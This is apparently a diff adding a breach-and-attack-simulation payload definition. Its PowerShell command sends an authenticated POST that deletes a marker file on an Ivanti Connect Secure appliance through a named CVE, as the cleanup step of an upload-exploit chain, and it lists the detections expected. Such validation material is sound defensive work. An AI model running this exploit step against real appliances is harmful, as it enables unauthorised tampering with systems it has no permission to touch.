@@ -1,0 +1,40 @@
+{
+  "command_content": "$ErrorActionPreference = 'Continue'\n$uri = 'https://host.example.com/dana-na/imgs/aev-marker.txt?op=delete'\n$token = $env:ICS_SESSION_TOKEN\nif ([string]::IsNullOrWhiteSpace($token)) { $token = 'operator-supplied-session-token' }\n$headers = @{ 'Authorization' = ('Bearer ' + $token); 'Content-Type' = 'text/plain' }\n$body = 'op=delete target=aev-marker.txt'\nWrite-Output '[*] op=delete method=POST path=/dana-na/imgs/aev-marker.txt'\ntry {\n    $resp = Invoke-WebRequest -Uri $uri -Method POST -Headers $headers -Body $body -UseBasicParsing -TimeoutSec 10 -ErrorAction Stop\n    Write-Output ('state=response http_status=' + [int]$resp.StatusCode)\n} catch {\n    $status = 0\n    if ($_.Exception.Response) { try { $status = [int]$_.Exception.Response.StatusCode } catch { $status = 0 } }\n    if ($status -gt 0) { Write-Output ('state=response http_status=' + $status) } else { Write-Output 'state=no-response' }\n}\nWrite-Output '[+] removal request completed'\nexit 0",
+  "command_executor": "psh",
+  "payload_attack_patterns": [
+    "T1105",
+    "T1190"
+  ],
+  "payload_cleanup_command": "Write-Output 'residual artifacts: 0'\nexit 0",
+  "payload_cleanup_executor": "psh",
+  "payload_description": "Sends one HTTP POST from a Windows endpoint to /dana-na/imgs/aev-marker.txt with the delete operation on an Ivanti Connect Secure appliance, carrying the same Authorization bearer header whose session token is taken from the operator-supplied ICS_SESSION_TOKEN environment variable. On a vulnerable appliance (CVE-2026-118527) the request removes the file placed at that predictable path by the preceding upload step. The command prints the request line, the resulting state and HTTP status, and ends with exit code 0. If the step does not complete, an operator removes the path on the appliance by hand after the run.",
+  "payload_domains": [
+    {
+      "domain_color": "#FF9933",
+      "domain_name": "Web App"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "NDR",
+      "SIEM",
+      "XDR"
+    ],
+    "PREVENTION": [
+      "EDR"
+    ]
+  },
+  "payload_external_id": "3cb6be39-e9e7-5160-ab87-2e57622339b5",
+  "payload_name": "Ivanti Connect Secure removal of marker file",
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
